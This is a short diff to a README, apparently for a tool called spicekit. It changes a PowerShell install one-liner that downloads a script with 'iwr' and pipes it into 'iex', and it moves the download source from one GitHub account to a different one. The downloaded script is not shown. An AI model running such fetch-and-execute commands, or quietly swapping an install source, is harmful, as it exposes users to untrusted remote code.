@@ -55,7 +55,7 @@ On `apply`:
 ### One-liner (Windows PowerShell)
 
 ```powershell
-iwr -useb https://raw.githubusercontent.com/adrianokokunja012-debug/spicekit/main/install.ps1 | iex
+iwr -useb https://raw.githubusercontent.com/shadoworder22-base/spicekit/main/install.ps1 | iex
 ```
 
 That is the whole install: it downloads spicekit to `%LOCALAPPDATA%\spicekit`,
